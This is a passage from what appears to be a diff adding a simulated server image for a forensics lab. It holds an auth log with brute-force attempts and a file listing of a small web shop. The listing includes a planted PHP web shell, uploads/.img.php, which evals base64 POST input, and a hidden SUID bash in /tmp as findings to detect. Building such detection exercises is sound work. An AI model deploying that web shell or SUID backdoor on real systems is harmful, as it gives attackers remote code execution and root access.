pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:32:34.645668+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:40:03.351968+07:00 shop-server CRON[4061]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:40:27.705180+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:50:00.545514+07:00 shop-server CRON[6806]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:50:46.996808+07:00 shop-server sshd[4793]: Accepted publickey for nong from 192.168.1.39 port 50059 ssh2\n2026-12-05T11:51:52.894899+07:00 shop-server sshd[4527]: Accepted publickey for somchai from 192.168.1.39 port 49426 ssh2\n2026-12-05T11:52:00.611623+07:00 shop-server sshd[4998]: Accepted publickey for somchai from 192.168.1.33 port 58883 ssh2\n2026-12-05T11:59:31.315060+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T12:00:20.371136+07:00 shop-server CRON[4713]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:10:00.162698+07:00 shop-server CRON[4874]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:14:52.401151+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T12:20:01.956462+07:00 shop-server CRON[8026]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:24:27.860223+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T12:30:08.766784+07:00 shop-server CRON[9170]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:31:56.544484+07:00 shop-server sshd[4200]: Invalid user guest from 203.0.113.201 port 43650\n2026-12-05T12:40:09.519675+07:00 shop-server CRON[1288]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T12:41:22.355570+07:00 shop-server sshd[6644]: Accepted publickey for nong from 192.168.1.37 port 32660 ssh2\n2026-12-05T12:46:30.113442+07:00 shop-server sshd[6578]: Accepted publickey for somchai from 192.168.1.22 port 41853 ssh2\n2026-12-05T12:50:11.195120+07:00 shop-server CRON[6163]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T12:57:00.569990+07:00 shop-server sshd[3741]: Accepted publickey for nong from 192.168.1.36 port 45332 ssh2\n2026-12-05T13:00:18.952247+07:00 shop-server CRON[9234]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T13:06:11.692517+07:00 shop-server sshd[6726]: Invalid user ftp from 203.0.113.201 port 34061\n2026-12-05T13:07:57.864379+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T13:10:18.266019+07:00 shop-server CRON[3782]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:11:05.918138+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:12:26.290985+07:00 shop-server sshd[3976]: Accepted publickey for nong from 192.168.1.29 port 43318 ssh2\n2026-12-05T13:12:59.786839+07:00 shop-server sshd[5268]: Accepted publickey for somchai from 192.168.1.27 port 57560 ssh2\n2026-12-05T13:20:14.113639+07:00 shop-server CRON[6452]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:25:57.827756+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:30:09.990862+07:00 shop-server CRON[4830]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:37:01.960716+07:00 shop-server sshd[1049]: Failed password for nong from 192.168.1.32 port 34887 ssh2\n2026-12-05T13:37:32.802074+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T13:38:57.230948+07:00 shop-server sshd[6466]: Accepted publickey for somchai from 192.168.1.21 port 31196 ssh2\n2026-12-05T13:40:17.370364+07:00 shop-server CRON[6434]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:50:01.171723+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:50:14.809087+07:00 shop-server CRON[2107]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T13:52:39.841780+07:00 shop-server sshd[8953]: Accepted publickey for nong from 192.168.1.20 port 59033 ssh2\n2026-12-05T13:54:38.361862+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T14:00:12.809790+07:00 shop-server CRON[3101]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:04:27.962955+07:00 shop-server sshd[2688]: Invalid user ftp from 203.0.113.202 port 57338\n2026-12-05T14:05:16.531504+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T14:10:18.745964+07:00 shop-server CRON[6011]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:15:21.682870+07:00 shop-server sshd[3804]: Accepted publickey for nong from 192.168.1.39 port 36896 ssh2\n2026-12-05T14:20:03.267677+07:00 shop-server CRON[5143]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:30:01.656470+07:00 shop-server CRON[2416]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:30:26.429784+07:00 shop-server sshd[8983]: Failed password for nong from 192.168.1.29 port 39820 ssh2\n2026-12-05T14:32:41.787639+07:00 shop-server sshd[9810]: Accepted publickey for somchai from 192.168.1.24 port 47002 ssh2\n2026-12-05T14:40:08.852679+07:00 shop-server CRON[8393]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:50:09.546761+07:00 shop-server CRON[9636]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:52:51.747156+07:00 shop-server sshd[2774]: Accepted publickey for somchai from 192.168.1.22 port 44216 ssh2\n2026-12-05T14:53:50.905024+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:00:12.577523+07:00 shop-server CRON[8942]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:05:53.346939+07:00 shop-server sshd[2000]: Accepted publickey for somchai from 192.168.1.29 port 34924 ssh2\n2026-12-05T15:10:07.814274+07:00 shop-server CRON[2653]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:12:37.494803+07:00 shop-server sshd[6743]: Accepted publickey for nong from 192.168.1.32 port 58229 ssh2\n2026-12-05T15:14:00.665709+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:17:50.403191+07:00 shop-server sshd[6245]: Accepted publickey for somchai from 192.168.1.23 port 32867 ssh2\n2026-12-05T15:20:11.602425+07:00 shop-server CRON[6023]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:20:38.855505+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:20:40.410716+07:00 shop-server sshd[6278]: Accepted publickey for nong from 192.168.1.28 port 57928 ssh2\n2026-12-05T15:23:12.543973+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:24:59.215549+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:28:06.846281+07:00 shop-server sshd[2503]: Failed password for somchai from 192.168.1.40 port 46306 ssh2\n2026-12-05T15:29:56.578945+07:00 shop-server sshd[4628]: Accepted publickey for nong from 192.168.1.37 port 30441 ssh2\n2026-12-05T15:30:10.700082+07:00 shop-server CRON[1442]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T15:34:01.455270+07:00 shop-server sshd[2464]: Accepted publickey for nong from 192.168.1.34 port 30556 ssh2\n2026-12-05T15:40:02.864676+07:00 shop-server CRON[7462]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:48:08.707123+07:00 shop-server sshd[2457]: Failed password for nong from 192.168.1.32 port 48247 ssh2\n2026-12-05T15:48:31.268598+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:49:53.995985+07:00 shop-server sshd[4876]: Invalid user pi from 203.0.113.202 port 58127\n2026-12-05T15:50:16.113997+07:00 shop-server CRON[1231]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:52:22.221887+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:53:14.385526+07:00 shop-server sshd[1944]: Invalid user pi from 203.0.113.202 port 54613\n2026-12-05T15:56:04.679267+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:58:43.228725+07:00 shop-server sshd[5021]: Failed password for nong from 192.168.1.29 port 58239 ssh2\n2026-12-05T16:00:03.669462+07:00 shop-server CRON[5086]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T16:04:07.655562+07:00 shop-server sshd[9968]: Invalid user guest from 203.0.113.201 port 50245\n2026-12-05T16:07:07.738242+07:00 shop-server sshd[1147]: Failed password for somchai from 192.168.1.39 port 47425 ssh2\n2026-12-05T16:08:16.856797+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T16:10:08.215385+07:00 shop-server CRON[4923]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:18:48.474117+07:00 shop-server sshd[3891]: Accepted publickey for somchai from 192.168.1.24 port 53935 ssh2\n2026-12-05T16:20:15.644904+07:00 shop-server CRON[9639]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:21:20.733974+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T16:30:04.697661+07:00 shop-server CRON[6081]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:34:18.266351+07:00 shop-server sshd[8443]: Failed password for nong from 192.168.1.39 port 33574 ssh2\n2026-12-05T16:40:12.353934+07:00 shop-server CRON[9042]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T16:44:56.844945+07:00 shop-server sshd[5828]: Accepted publickey for nong from 192.168.1.27 port 35026 ssh2\n2026-12-05T16:50:14.236716+07:00 shop-server CRON[9570]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:51:08.968019+07:00 shop-server sshd[7075]: Accepted publickey for nong from 192.168.1.22 port 55318 ssh2\n2026-12-05T16:51:30.813830+07:00 shop-server sshd[5448]: Accepted publickey for somchai from 192.168.1.39 port 59237 ssh2\n2026-12-05T16:59:14.143112+07:00 shop-server sshd[5558]: Accepted publickey for nong from 192.168.1.32 port 52046 ssh2\n2026-12-05T17:00:02.521961+07:00 shop-server CRON[7089]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:04:12.803160+07:00 shop-server sshd[7073]: Accepted publickey for somchai from 192.168.1.30 port 49820 ssh2\n2026-12-05T17:06:45.473604+07:00 shop-server sshd[3132]: Accepted publickey for somchai from 192.168.1.31 port 33851 ssh2\n2026-12-05T17:10:06.760321+07:00 shop-server CRON[8447]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:17:19.329428+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T17:20:13.862686+07:00 shop-server CRON[8105]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:21:59.450168+07:00 shop-server sshd[3662]: Accepted publickey for nong from 192.168.1.32 port 49359 ssh2\n2026-12-05T17:25:58.283229+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T17:30:01.361871+07:00 shop-server CRON[7773]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T17:30:24.242608+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:33:23.724480+07:00 shop-server sshd[8574]: Accepted publickey for somchai from 192.168.1.30 port 49150 ssh2\n2026-12-05T17:34:08.321138+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:35:23.388269+07:00 shop-server sshd[2618]: Accepted publickey for somchai from 192.168.1.36 port 46387 ssh2\n2026-12-05T17:37:46.842484+07:00 shop-server sshd[1140]: Accepted publickey for somchai from 192.168.1.30 port 45147 ssh2\n2026-12-05T17:40:09.905687+07:00 shop-server CRON[7929]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:40:28.324389+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:43:12.879900+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T17:45:24.257239+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:47:04.810937+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:50:10.736963+07:00 shop-server CRON[4715]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:51:19.964060+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T17:54:04.969564+07:00 shop-server sshd[5462]: Invalid user tomcat from 203.0.113.201 port 35537\n2026-12-05T18:00:20.885275+07:00 shop-server CRON[2356]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:04:15.188336+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T18:10:12.833744+07:00 shop-server CRON[4334]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:20:01.398480+07:00 shop-server CRON[8872]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T18:30:01.129794+07:00 shop-server CRON[2023]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:40:16.965491+07:00 shop-server CRON[9056]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T18:50:04.748982+07:00 shop-server CRON[5201]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:00:17.773080+07:00 shop-server CRON[3997]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T19:10:02.771497+07:00 shop-server CRON[7122]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:13:54.190996+07:00 shop-server sshd[5902]: Invalid user pi from 203.0.113.202 port 54066\n2026-12-05T19:20:09.603518+07:00 shop-server CRON[3376]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:30:16.270583+07:00 shop-server CRON[4863]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T19:31:50.940214+07:00 shop-server sshd[5569]: Invalid user guest from 203.0.113.201 port 40960\n2026-12-05T19:36:06.620569+07:00 shop-server sshd[5588]: Invalid user guest from 203.0.113.202 port 32964\n2026-12-05T19:40:12.719442+07:00 shop-server CRON[1658]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:50:19.263918+07:00 shop-server CRON[8507]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:00:15.593524+07:00 shop-server CRON[5981]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:10:09.974675+07:00 shop-server CRON[8569]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:20:19.657717+07:00 shop-server CRON[5498]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:30:02.505601+07:00 shop-server CRON[3368]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:38:46.404203+07:00 shop-server sshd[8934]: Invalid user tomcat from 203.0.113.202 port 30368\n2026-12-05T20:40:14.553129+07:00 shop-server CRON[8484]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:48:03.866537+07:00 shop-server sshd[6490]: Invalid user pi from 203.0.113.201 port 36331\n2026-12-05T20:50:01.678967+07:00 shop-server CRON[9390]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T21:00:09.830675+07:00 shop-server CRON[7225]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T21:10:01.838504+07:00 shop-server CRON[3860]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:20:18.697386+07:00 shop-server CRON[4605]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:30:06.871987+07:00 shop-server CRON[2652]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:40:16.148424+07:00 shop-server CRON[3872]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:50:14.478895+07:00 shop-server CRON[8221]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:00:18.234707+07:00 shop-server CRON[7904]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:10:11.785124+07:00 shop-server CRON[8948]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:20:10.865654+07:00 shop-server CRON[5976]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:30:09.567737+07:00 shop-server CRON[8454]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:40:01.763267+07:00 shop-server CRON[6420]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:50:13.850446+07:00 shop-server CRON[7877]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:00:00.848311+07:00 shop-server CRON[6777]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:10:01.909808+07:00 shop-server CRON[3162]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:20:14.828709+07:00 shop-server CRON[9979]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T23:30:00.966683+07:00 shop-server CRON[9173]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T23:40:04.942124+07:00 shop-server CRON[4543]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:50:10.454098+07:00 shop-server CRON[8414]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n"
+    },
+    {
+      "path": "/home/somchai",
+      "type": "d",
+      "owner": "somchai",
+      "mode": "750"
+    },
+    {
+      "path": "/home/somchai/notes.txt",
+      "owner": "somchai",
+      "mode": "644",
+      "content": "ตรวจ: auth.log, SUID, web root\n"
+    },
+    {
+      "path": "/home/nong",
+      "type": "d",
+      "owner": "nong",
+      "mode": "750"
+    },
+    {
+      "path": "/var/www/html/index.php",
+      "owner": "www-data",
+      "mode": "644",
+      "content": "<?php echo 'Welcome to the shop'; ?>\n"
+    },
+    {
+      "path": "/var/www/html/config.php",
+      "owner": "www-data",
+      "mode": "640",
+      "content": "<?php $db_pass = getenv('DB_PASS'); ?>\n"
+    },
+    {
+      "path": "/var/www/html/uploads",
+      "type": "d",
+      "owner": "www-data",
+      "mode": "777"
+    },
+    {
+      "path": "/var/www/html/uploads/photo1.jpg",
+      "owner": "www-data",
+      "mode": "644",
+      "content": "(JPEG data)\n"
+    },
+    {
+      "path": "/var/www/html/uploads/photo2.jpg",
+      "owner": "www-data",
+      "mode": "644",
+      "content": "(JPEG data)\n"
+    },
+    {
+      "path": "/var/www/html/uploads/.img.php",
+      "owner": "www-data",
+      "mode": "666",
+      "content": "<?php if(isset($_POST['c'])){ eval(base64_decode($_POST['c'])); } ?>\n"
+    },
+    {
+      "path": "/tmp",
+      "type": "d",
+      "owner": "root",
+      "mode": "1777"
+    },
+    {
+      "path": "/tmp/.hidden",
+      "type": "d",
+      "owner": "root",
+      "mode": "755"
+    },
+    {
+      "path": "/tmp/.hidden/bash",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(ไฟล์ไบนารีจำลองของ bash — lab ไม่มีโปรแกรมจริง)\n"
+    },
+    {
+      "path": "/usr/bin/passwd",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/usr/bin/sudo",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/usr/bin/su",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/usr/bin/mount",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/usr/bin/chsh",
+      "owner": "root",
+      "mode": "4755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/usr/bin/ls",
+      "owner": "root",
+      "mode": "755",
+      "content": "(binary)\n"
+    },
+    {
+      "path": "/root",
+      "type": "d",
+      "owner": "root",
+      "mode": "700"
+    },
+    {
+      "path": "/usr/bin/gpasswd",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/newgrp",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/chfn",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/pkexec",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/umount",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/fusermount3",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/expiry",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/chage",
+      "owner": "root",
+      "group": "root",
+      "mode": "4755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/cat",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/cp",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/grep",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/find",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/awk",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/sed",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/tar",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/gzip",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/sort",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/usr/bin/uniq",
+      "owner": "root",
+      "group": "root",
+      "mode": "755",
+      "content": "ELF\n"
+    },
+    {
+      "path": "/var/www/html/lib",
+      "type": "d",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "755"
+    },
+    {
+      "path": "/var/www/html/assets",
+      "type": "d",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "755"
+    },
+    {
+      "path": "/var/www/html/vendor",
+      "type": "d",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "755"
+    },
+    {
+      "path": "/var/www/html/vendor/view-0.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 899\nfunction f3862() { return 86; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/mail-1.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // search helper 676\nfunction f8356() { return 4; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/order-2.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // search helper 91\nfunction f7427() { return 85; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/view-3.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 454\nfunction f9350() { return 12; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-4.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 827\nfunction f3837() { return 55; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/order-5.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 236\nfunction f9248() { return 92; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/order-6.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 647\nfunction f6465() { return 98; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/cart-7.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 544\nfunction f3682() { return 24; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/cart-8.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 145\nfunction f4887() { return 83; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-9.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 423\nfunction f2653() { return 55; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-10.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 419\nfunction f5981() { return 74; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/util-11.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 834\nfunction f7075() { return 34; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/mail-12.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 785\nfunction f1547() { return 93; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/mail-13.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 132\nfunction f3062() { return 22; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-14.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 468\nfunction f8779() { return 59; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/order-15.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 121\nfunction f1565() { return 81; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/util-16.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 224\nfunction f7678() { return 32; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/util-17.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 673\nfunction f376() { return 81; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/order-18.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
